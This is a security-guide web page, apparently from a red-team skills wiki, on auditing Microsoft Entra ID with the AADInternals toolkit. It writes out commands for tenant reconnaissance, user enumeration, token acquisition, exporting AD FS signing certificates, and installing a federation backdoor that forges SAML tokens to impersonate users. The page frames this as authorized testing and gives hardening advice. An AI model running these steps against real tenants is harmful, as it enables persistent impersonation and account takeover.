@@ -1,0 +1,272 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Auditing Entra ID with AADInternals | risks.dev</title>
+<meta name="description" content="Drive the AADInternals PowerShell toolkit to perform Microsoft Entra ID tenant reconnaissance, access-token acquisition across Microsoft APIs, and...">
+<link rel="canonical" href="https://risks.dev/wiki/guides/auditing-entra-id-with-aadinternals">
+<meta property="og:title" content="Auditing Entra ID with AADInternals | risks.dev">
+<meta property="og:description" content="Drive the AADInternals PowerShell toolkit to perform Microsoft Entra ID tenant reconnaissance, access-token acquisition across Microsoft APIs, and...">
+<meta property="og:url" content="https://risks.dev/wiki/guides/auditing-entra-id-with-aadinternals">
+<meta property="og:type" content="website">
+<meta name="agent:instructions" content="Use this search API to find security guides on this site with keywords, instead of crawling individual pages. Results are returned in Markdown.">
+<meta name="agent:endpoint" content="https://risks.dev/.well-known/search?q={query}">
+<meta name="agent:method" content="GET">
+<meta name="agent:documentation" content="https://developers.cloudflare.com/ai-search/how-to/search-for-agents/">
+<link rel="icon" href="/favicon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="/site.css">
+<script src="/webmcp.js" defer></script>
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+<header class="top wrap">
+  <a class="brand" href="/"><img src="/favicon.svg" alt="" width="28" height="28">risks.dev</a>
+  <nav aria-label="Main"><a href="/#connect">Connect</a><a href="/wiki">Wiki</a><a href="/support">Support</a></nav>
+</header>
+<main id="main">
+<article class="wrap prose wiki">
+<nav class="crumbs" aria-label="Breadcrumb"><a href="/wiki">Wiki</a> <span aria-hidden="true">/</span> <a href="/wiki/guides">Guides</a> <span aria-hidden="true">/</span> <a href="/wiki/subjects/identity-access-management">Identity access management</a></nav>
+<h1>Auditing Entra ID with AADInternals</h1>
+<p class="lead">Drive the AADInternals PowerShell toolkit to perform Microsoft Entra ID tenant reconnaissance, access-token acquisition across Microsoft APIs, and federation/AD FS backdoor testing (Golden SAML, T1606.002) for defensive validation. Use during an authorized Entra ID/Microsoft 365 red-team assessment to map external attack surface or verify AD FS signing certs resist Golden SAML.</p>
+<p class="notice"><strong>Authorized testing only.</strong> This guide covers attack or security testing techniques. Use it only on systems you own or have written permission to test.</p>
+<details class="toc"><summary>On this page</summary><ul><li><a href="#s-overview">Overview</a></li><li><a href="#s-when-to-use">When to Use</a></li><li><a href="#s-prerequisites">Prerequisites</a></li><li><a href="#s-objectives">Objectives</a></li><li><a href="#s-mitre-att-ck-mapping">MITRE ATT&amp;CK Mapping</a></li><li><a href="#s-workflow">Workflow</a></li><li><a href="#s-tools-and-resources">Tools and Resources</a></li><li><a href="#s-cmdlet-quick-reference">Cmdlet Quick Reference</a></li><li><a href="#s-validation-criteria">Validation Criteria</a></li></ul></details>
+<blockquote>
+<p><strong>Legal Notice:</strong> This skill is for authorized security testing, red-team engagements, and educational purposes only. AADInternals can forge SAML tokens and install federation backdoors that grant persistent impersonation of any tenant user. Use only against tenants you own or have explicit written authorization (rules of engagement) to test. Unauthorized use violates the Computer Fraud and Abuse Act and equivalent laws.</p>
+</blockquote>
+<h2 id="s-overview">Overview</h2>
+<p>AADInternals is the most comprehensive offensive/administrative PowerShell toolkit for Microsoft Entra ID (formerly Azure AD), Azure AD Connect, and Active Directory Federation Services (AD FS), authored by Dr. Nestori Syynimaa (Gerenios / Secureworks). It exposes hundreds of cmdlets (all prefixed <code>AADInt</code>) covering unauthenticated outsider reconnaissance, access-token acquisition for every Microsoft API, directory manipulation, AD FS/PTA attacks, and the technique it is most famous for: <strong>federation backdoors</strong> that abuse the <code>Set-MsolDomainFederationSettings</code> / <code>ConvertTo-AADIntBackdoor</code> path so an attacker who controls a federated domain&#39;s <code>IssuerUri</code> can mint SAML tokens for arbitrary users — mapping to MITRE ATT&amp;CK <strong>T1606.002 (Forge Web Credentials: SAML Tokens)</strong>, the same class of technique used in the SolarWinds (Golden SAML) intrusions.</p>
+<p>The toolkit separates capabilities by required position. <code>Invoke-AADIntReconAsOutsider</code> and <code>Get-AADIntLoginInformation</code> require no credentials — they query public endpoints (<code>getuserrealm</code>, OpenID configuration, autodiscover) to reveal verified domains, tenant ID, federation type, brand, and whether Desktop/Seamless SSO is enabled. With a foothold, <code>Get-AADIntAccessTokenFor*</code> cmdlets acquire tokens for Azure AD Graph, Microsoft Graph, Exchange Online, SharePoint, Azure Core Management, and more, optionally caching them so subsequent cmdlets reuse them. With Global Administrator (or a synced AD Connect account), the toolkit can read directory secrets, manipulate users, and establish the federation backdoor.</p>
+<p>This skill drives AADInternals through a defensive-validation lens: confirm what an external attacker can learn, what a low-privileged token reaches, and whether federation/AD FS configuration would allow Golden SAML — then produce evidence and hardening recommendations.</p>
+<h2 id="s-when-to-use">When to Use</h2>
+<ul>
+<li>During an authorized Entra ID / Microsoft 365 red-team or assumed-breach assessment</li>
+<li>To enumerate external attack surface (verified domains, federation type, SSO) before credential attacks</li>
+<li>To validate that federation and AD FS token-signing certificates are protected against Golden SAML</li>
+<li>To test token acquisition and replay across Microsoft first-party APIs</li>
+<li>When building detections (pair with the blue-team Graph-log hunting skill) and you need real AADInternals telemetry</li>
+</ul>
+<h2 id="s-prerequisites">Prerequisites</h2>
+<ul>
+<li>Written authorization covering identity-attack and federation-backdoor testing</li>
+<li>Windows host with PowerShell 5.1+ (or PowerShell 7 on the supported subset)</li>
+<li>For backdoor/federation tests: Global Administrator (or equivalent) in the target tenant, in scope per the ROE</li>
+<li>Install the module from the PowerShell Gallery:<pre tabindex="0"><code>Install-Module AADInternals -Scope CurrentUser
+Import-Module AADInternals
+# Cross-platform AsOutsider-only reimplementation (no creds) is also available:
+#   https://github.com/synacktiv/AADOutsider-py</code></pre>
+</li>
+<li>Familiarity with SAML/WS-Federation, OAuth tokens, and Azure AD Connect</li>
+</ul>
+<h2 id="s-objectives">Objectives</h2>
+<ul>
+<li>Perform unauthenticated tenant reconnaissance and enumerate verified domains, tenant ID, and federation type</li>
+<li>Acquire and cache access tokens for Microsoft first-party APIs</li>
+<li>Enumerate users/groups/roles with an authenticated token</li>
+<li>Test the federation backdoor / Golden SAML path in a controlled, authorized manner</li>
+<li>Document exposure and deliver hardening recommendations (token-signing cert protection, federation monitoring)</li>
+</ul>
+<h2 id="s-mitre-att-ck-mapping">MITRE ATT&amp;CK Mapping</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>ID</th>
+<th>Technique</th>
+<th>Application in this skill</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>T1606.002</td>
+<td>Forge Web Credentials: SAML Tokens</td>
+<td><code>ConvertTo-AADIntBackdoor</code> + <code>New-AADIntSAMLToken</code> forge SAML tokens for arbitrary users via a controlled federation <code>IssuerUri</code> (Golden SAML)</td>
+</tr>
+</tbody></table></div>
+<p>Related techniques: <strong>T1087.004</strong> Account Discovery: Cloud Account (recon), <strong>T1528</strong> Steal Application Access Token (token acquisition), <strong>T1556.007</strong> Modify Authentication Process: Hybrid Identity (federation/PTA backdoors).</p>
+<h2 id="s-workflow">Workflow</h2>
+<h3 id="s-step-1-unauthenticated-outsider-reconnaissance">Step 1: Unauthenticated outsider reconnaissance</h3>
+<p>No credentials required. Identify verified domains, tenant ID, federation type, brand, and SSO status.</p>
+<pre tabindex="0"><code># Full outsider recon for a domain (table output)
+Invoke-AADIntReconAsOutsider -DomainName &quot;target.com&quot; | Format-Table
+
+# Login/realm details: federation vs managed, AuthURL, brand
+Get-AADIntLoginInformation -Domain &quot;target.com&quot;
+
+# Tenant GUID
+Get-AADIntTenantID -Domain &quot;target.com&quot;</code></pre>
+<h3 id="s-step-2-external-user-enumeration-optional-noisy">Step 2: External user enumeration (optional, noisy)</h3>
+<p>Validate whether usernames exist via the GetCredentialType / autologon endpoints.</p>
+<pre tabindex="0"><code># Supply a list of candidate UPNs to test existence
+Invoke-AADIntUserEnumerationAsOutsider -UserName &quot;user1@target.com&quot;
+# Or pipe many:
+Get-Content .\users.txt | Invoke-AADIntUserEnumerationAsOutsider</code></pre>
+<h3 id="s-step-3-acquire-and-cache-access-tokens">Step 3: Acquire and cache access tokens</h3>
+<p>With valid credentials (or an interactive prompt), obtain tokens for the API you need. <code>-SaveToCache</code> lets later cmdlets reuse the token automatically.</p>
+<pre tabindex="0"><code># Azure AD Graph (legacy graph.windows.net) token, cached
+Get-AADIntAccessTokenForAADGraph -SaveToCache
+
+# Microsoft Graph (graph.microsoft.com)
+$mg = Get-AADIntAccessTokenForMSGraph
+
+# Exchange Online
+$exo = Get-AADIntAccessTokenForEXO</code></pre>
+<h3 id="s-step-4-authenticated-directory-enumeration">Step 4: Authenticated directory enumeration</h3>
+<p>Using a cached/acquired token, read directory objects to map privilege.</p>
+<pre tabindex="0"><code># Global tenant info (uses cached AAD Graph token)
+Get-AADIntTenantDetails
+
+# Enumerate users and look for privileged / synced accounts
+Get-AADIntUsers | Select-Object UserPrincipalName, DirSyncEnabled, ImmutableId</code></pre>
+<h3 id="s-step-5-inspect-federation-ad-fs-configuration">Step 5: Inspect federation / AD FS configuration</h3>
+<p>Determine whether the tenant uses federated domains and where token-signing keys live — the prerequisite for Golden SAML.</p>
+<pre tabindex="0"><code># If you have access to the AD FS server, export the token-signing certificate
+Export-AADIntADFSSigningCertificate -Path .\adfs_signing.pfx
+# Read AD FS configuration / encryption keys (on the AD FS box or via DKM)
+Get-AADIntADFSConfiguration -Server adfs.target.com</code></pre>
+<h3 id="s-step-6-federation-backdoor-golden-saml-authorized-only">Step 6: Federation backdoor / Golden SAML (authorized only)</h3>
+<p>Convert a domain to a backdoor by setting a known <code>IssuerUri</code>, then forge a SAML token for a target user using that domain&#39;s <code>ImmutableId</code>. <strong>Only in a controlled tenant with explicit authorization.</strong></p>
+<pre tabindex="0"><code># Requires a Global Admin token (AAD Graph) cached in Step 3
+ConvertTo-AADIntBackdoor -DomainName &quot;backdoor.target.com&quot;
+# Output includes the IssuerUri to reuse when forging tokens.
+
+# Forge a SAML token impersonating a user (ImmutableId from Get-AADIntUsers)
+$saml = New-AADIntSAMLToken -ImmutableID &quot;UQ989+t6fEq9/0ogYtt1pA==&quot; `
+    -Issuer &quot;http://backdoor.target.com/adfs/services/trust/&quot; -UseBuiltInCertificate
+
+# Use the forged token to open a portal session as the impersonated user
+Open-AADIntOffice365Portal -SAMLToken $saml</code></pre>
+<h3 id="s-step-7-document-exposure-and-harden">Step 7: Document exposure and harden</h3>
+<p>Capture exactly what recon revealed, which tokens/APIs were reachable, and whether the backdoor/Golden SAML path succeeded. Recommend: protect AD FS token-signing certs (HSM, restricted DKM access), alert on new/changed federation trusts, monitor <code>Set-DomainAuthentication</code>/<code>Set-MsolDomainFederationSettings</code>, and migrate where feasible to managed (cloud) authentication.</p>
+<h2 id="s-tools-and-resources">Tools and Resources</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Resource</th>
+<th>Purpose</th>
+<th>Source</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>AADInternals</td>
+<td>Entra ID / AD FS attack &amp; admin toolkit</td>
+<td><a href="https://github.com/Gerenios/AADInternals" rel="nofollow noopener">https://github.com/Gerenios/AADInternals</a></td>
+</tr>
+<tr>
+<td>AADInternals docs</td>
+<td>Cmdlet reference and technique writeups</td>
+<td><a href="https://aadinternals.com/aadinternals/" rel="nofollow noopener">https://aadinternals.com/aadinternals/</a></td>
+</tr>
+<tr>
+<td>AADOutsider-py</td>
+<td>Cross-platform AsOutsider reimplementation</td>
+<td><a href="https://github.com/synacktiv/AADOutsider-py" rel="nofollow noopener">https://github.com/synacktiv/AADOutsider-py</a></td>
+</tr>
+<tr>
+<td>Golden SAML background</td>
+<td>Federation backdoor technique writeup</td>
+<td><a href="https://aadinternals.com/post/aadbackdoor/" rel="nofollow noopener">https://aadinternals.com/post/aadbackdoor/</a></td>
+</tr>
+<tr>
+<td>MITRE T1606.002</td>
+<td>Forge Web Credentials: SAML Tokens</td>
+<td><a href="https://attack.mitre.org/techniques/T1606/002/" rel="nofollow noopener">https://attack.mitre.org/techniques/T1606/002/</a></td>
+</tr>
+</tbody></table></div>
+<h2 id="s-cmdlet-quick-reference">Cmdlet Quick Reference</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Cmdlet</th>
+<th>Position</th>
+<th>Purpose</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>Invoke-AADIntReconAsOutsider</code></td>
+<td>None</td>
+<td>Verified domains, tenant ID, federation type, SSO</td>
+</tr>
+<tr>
+<td><code>Get-AADIntLoginInformation</code></td>
+<td>None</td>
+<td>Realm/login details for a domain</td>
+</tr>
+<tr>
+<td><code>Get-AADIntTenantID</code></td>
+<td>None</td>
+<td>Tenant GUID</td>
+</tr>
+<tr>
+<td><code>Invoke-AADIntUserEnumerationAsOutsider</code></td>
+<td>None</td>
+<td>Validate user existence</td>
+</tr>
+<tr>
+<td><code>Get-AADIntAccessTokenForAADGraph</code></td>
+<td>Creds</td>
+<td>Azure AD Graph token (<code>-SaveToCache</code>)</td>
+</tr>
+<tr>
+<td><code>Get-AADIntAccessTokenForMSGraph</code></td>
+<td>Creds</td>
+<td>Microsoft Graph token</td>
+</tr>
+<tr>
+<td><code>Get-AADIntAccessTokenForEXO</code></td>
+<td>Creds</td>
+<td>Exchange Online token</td>
+</tr>
+<tr>
+<td><code>Get-AADIntUsers</code></td>
+<td>Token</td>
+<td>Enumerate directory users</td>
+</tr>
+<tr>
+<td><code>ConvertTo-AADIntBackdoor</code></td>
+<td>Global Admin</td>
+<td>Convert a domain into a federation backdoor</td>
+</tr>
+<tr>
+<td><code>New-AADIntSAMLToken</code></td>
+<td>Backdoor</td>
+<td>Forge a SAML token for a user (Golden SAML)</td>
+</tr>
+<tr>
+<td><code>Open-AADIntOffice365Portal</code></td>
+<td>SAML token</td>
+<td>Open a portal session as the impersonated user</td>
+</tr>
+</tbody></table></div>
+<h2 id="s-validation-criteria">Validation Criteria</h2>
+<ul>
+<li><input disabled="" type="checkbox"> Outsider recon completed; verified domains, tenant ID, and federation type recorded</li>
+<li><input disabled="" type="checkbox"> User enumeration tested (or documented as out of scope)</li>
+<li><input disabled="" type="checkbox"> Access token acquired and cached for at least one Microsoft API</li>
+<li><input disabled="" type="checkbox"> Authenticated directory enumeration performed (users/roles, synced accounts noted)</li>
+<li><input disabled="" type="checkbox"> Federation / AD FS configuration assessed for token-signing key exposure</li>
+<li><input disabled="" type="checkbox"> Backdoor / Golden SAML path tested in an authorized controlled tenant or documented as out of scope</li>
+<li><input disabled="" type="checkbox"> Exposure documented with concrete impact</li>
+<li><input disabled="" type="checkbox"> Hardening recommendations delivered (cert protection, federation monitoring, managed auth migration)</li>
+</ul>
+
+<h2 id="about-this-guide">About this guide</h2>
+<ul>
+<li>Subject: <a href="/wiki/subjects/identity-access-management">Identity access management</a></li>
+<li>Name to use with <a href="/wiki/mcp-tools#get_skill">get_skill</a>: <code>auditing-entra-id-with-aadinternals</code></li>
+<li>MITRE ATT&amp;CK: T1606.002</li>
+<li>NIST CSF: ID.AM-03</li>
+<li>Tools: <a href="/wiki/security-tools#t-aadinternals">AADInternals</a>, <a href="/wiki/security-tools#t-aadinternals-docs">AADInternals docs</a>, <a href="/wiki/security-tools#t-aadoutsider-py">AADOutsider-py</a>, <a href="/wiki/security-tools#t-golden-saml-background">Golden SAML background</a>, <a href="/wiki/security-tools#t-mitre-t1606-002">MITRE T1606.002</a></li>
+<li><a href="/skills/auditing-entra-id-with-aadinternals/SKILL.md">Markdown file</a></li>
+</ul>
+<p>From <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, <a href="/LICENSE.txt">Apache 2.0</a>. It can be wrong or out of date, so review commands before running them.</p>
+<h2 id="related-guides">Related guides</h2>
+<ul><li><a href="/wiki/guides/building-identity-federation-with-saml-azure-ad">Building Identity Federation with SAML Azure AD</a></li><li><a href="/wiki/guides/detecting-entra-offensive-tools-in-graph-logs">Detecting Entra Offensive Tools in Graph Logs</a></li><li><a href="/wiki/guides/attacking-entra-id-with-roadtools">Attacking Entra ID with ROADtools</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/detecting-privilege-escalation-attempts">Detecting Privilege Escalation Attempts</a></li><li><a href="/wiki/guides/performing-jwt-none-algorithm-attack">Performing JWT None Algorithm Attack</a> <span class="badge">Authorized testing</span></li></ul>
+</article>
+</main>
+<footer>
+  <div class="wrap">
+    <p>Skill guides: <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, used under the <a href="/LICENSE.txt">Apache 2.0 license</a>. risks.dev is an independent project and isn't affiliated with Anthropic.</p>
+    <nav aria-label="Footer"><a href="/support">Support</a><a href="/privacy">Privacy</a><a href="/llms.txt">llms.txt</a></nav>
+  </div>
+</footer>
+</body>
+</html>
